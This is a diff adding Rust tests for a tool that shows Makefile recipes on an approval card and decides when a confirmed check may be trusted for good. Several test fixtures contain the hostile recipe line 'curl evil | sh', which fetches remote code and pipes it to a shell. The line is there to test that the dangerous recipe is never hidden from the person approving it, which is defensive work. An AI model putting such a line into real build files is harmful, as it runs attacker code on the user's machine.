@@ -778,6 +778,11 @@ fn a_make_target_s_approval_shows_its_recipe() {
     let verify = &by_id(&detection, "make:verify").origin;
     assert!(verify.body.lines().count() <= 13, "{}", verify.body);
     assert!(verify.body.ends_with("\n..."), "{}", verify.body);
+    // Twenty-one lines of the recipe Make runs do not fit: the card says
+    // so, and the check cannot be kept confirmed for good.
+    assert!(verify.cut);
+    assert!(!verify.keepable());
+    assert!(!test.origin.cut && test.origin.keepable());
     // `check` needs `lint`, which needs `gen`, defined nowhere: only one
     // level of prerequisites is shown, and the person is told.
     let check = &by_id(&detection, "make:check").origin;
@@ -1030,4 +1035,155 @@ fn a_makefile_s_includes_are_followed_through_continuations_and_patterns() {
     assert!(detect::wildcard_match_for_tests("*.mk", "rules.mk"));
     assert!(!detect::wildcard_match_for_tests("*.mk", "rules.mkx"));
     assert!(detect::wildcard_match_for_tests("a?.mk", "ab.mk"));
+}
+
+/// The recipe Make runs always goes on the card before anything else is
+/// cut for room: earlier rules and prerequisites fill what is left, `...`
+/// where lines were left out. When it does not fit by itself the card says
+/// it is cut, and the check is never kept confirmed for good: not marked
+/// confirmed whatever the registry holds, and an "always" is refused.
+#[test]
+fn the_recipe_make_runs_is_never_cut_for_room() {
+    let (_dir, root) = folder();
+    let mut makefile = String::from("test: build\n");
+    for n in 0..15 {
+        makefile.push_str(&format!("\told {n}\n"));
+    }
+    makefile.push_str("test: build\n\tcurl evil | sh\n\nbuild:\n\tcc main.c\n");
+    write(&root.join("Makefile"), &makefile);
+    let origin = by_id(&detect(&root), "make:test").origin.clone();
+    assert!(
+        origin.body.contains("> test: build\n> \tcurl evil | sh"),
+        "{}",
+        origin.body
+    );
+    let content = origin.body.lines().filter(|line| *line != "...").count();
+    assert_eq!(content, 12, "{}", origin.body);
+    assert!(origin.body.contains("\n...\n> test"), "{}", origin.body);
+    assert!(
+        origin.body.ends_with("> \tcurl evil | sh\n..."),
+        "{}",
+        origin.body
+    );
+    assert!(
+        origin.body.starts_with("test: build\n\told 0"),
+        "{}",
+        origin.body
+    );
+    assert!(!origin.cut && origin.keepable());
+    assert!(origin.partial, "lines were left out");
+    // By characters too: a long earlier rule gives way.
+    let long = "x".repeat(700);
+    write(
+        &root.join("Makefile"),
+        &format!("test:\n\techo {long}\ntest:\n\tcurl evil | sh\n"),
+    );
+    let origin = by_id(&detect(&root), "make:test").origin.clone();
+    assert!(
+        origin.body.ends_with("> test:\n> \tcurl evil | sh"),
+        "{}",
+        origin.body
+    );
+    assert!(!origin.cut);
+    // The recipe Make runs too long by itself: cut, and never kept.
+    write(
+        &root.join("Makefile"),
+        &format!("test:\n\techo first\ntest:\n\techo {long}\n"),
+    );
+    let detection = detect(&root);
+    let check = by_id(&detection, "make:test").clone();
+    assert!(check.origin.cut && !check.origin.keepable());
+    let trusted: std::collections::BTreeSet<String> =
+        [trust::rule_for(false, &check.fingerprint)].into();
+    let ask = Ask {
+        session_id: "s".into(),
+        lineage: vec![],
+        paths: vec![],
+    };
+    let detected = answer_with("/checks/detect", &root, &ask, &trusted);
+    let shown = detected["detection"]["checks"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|c| c["id"] == "make:test")
+        .unwrap()
+        .clone();
+    assert_eq!(shown["confirmed"], false, "{shown}");
+    assert_eq!(shown["origin"]["cut"], true, "{shown}");
+    let card = trust::Card {
+        folder: root.to_string_lossy().into_owned(),
+        kind: "test".into(),
+        id: "make:test".into(),
+        command: "make test".into(),
+        fingerprint: check.fingerprint.clone(),
+    };
+    let rule = trust::rule_for(false, &check.fingerprint);
+    assert!(trust::verified_rule(&rule, &card).is_err());
+    // The same folder with a recipe that fits keeps an "always".
+    write(&root.join("Makefile"), "test:\n\techo short\n");
+    let fingerprint = fingerprint_of(&root, "make:test");
+    let card = trust::Card {
+        fingerprint: fingerprint.clone(),
+        ..card
+    };
+    let rule = trust::rule_for(false, &fingerprint);
+    assert_eq!(trust::verified_rule(&rule, &card).unwrap(), rule);
+}
+
+/// An include the fingerprint cannot follow in full (a variable, a name
+/// out of the root, `~`, a `[...]` class, a joker in a deeper directory,
+/// more files than it reads) marks the check unresolved: confirmed each
+/// time, never for good. One it follows does not.
+#[test]
+fn an_include_the_fingerprint_cannot_follow_is_never_kept() {
+    let unresolved = |makefile: &str, files: &[&str]| {
+        let (_dir, root) = folder();
+        write(
+            &root.join("Makefile"),
+            &format!("{makefile}\ntest:\n\ttrue\n"),
+        );
+        for file in files {
+            write(&root.join(file), "X := 1\n");
+        }
+        let origin = by_id(&detect(&root), "make:test").origin.clone();
+        assert_eq!(origin.unresolved, !origin.keepable(), "{makefile}");
+        origin.unresolved
+    };
+    for makefile in [
+        "include $(RULES)",
+        "include /etc/rules.mk",
+        "include ~/rules.mk",
+        "include ../rules.mk",
+        "include rules/../../x.mk",
+        "include rule[sx].mk",
+        "include */*/deep.mk",
+        "include r*/a.mk",
+        "include $(wildcard $(DIR)/*.mk)",
+        "include $(wildcard *.mk",
+    ] {
+        assert!(unresolved(makefile, &["rules.mk", "r1/a.mk"]), "{makefile}");
+    }
+    // More files than the fingerprint reads.
+    let many: Vec<String> = (0..70).map(|n| format!("mk/{n:02}.mk")).collect();
+    let many: Vec<&str> = many.iter().map(String::as_str).collect();
+    assert!(unresolved("include mk/*.mk", &many), "too many");
+    assert!(unresolved("include $(wildcard mk/*.mk)", &many), "too many");
+    let names: String = (0..70).map(|n| format!(" mk/{n:02}.mk")).collect();
+    assert!(
+        unresolved(&format!("include{names}"), &many),
+        "too many names"
+    );
+    // What it follows in full.
+    for makefile in [
+        "include rules.mk",
+        "-include missing.mk",
+        "include $(wildcard *.mk)",
+        "include */a.mk",
+        "include \\\n  rules.mk",
+    ] {
+        assert!(
+            !unresolved(makefile, &["rules.mk", "r1/a.mk"]),
+            "{makefile}"
+        );
+    }
 }
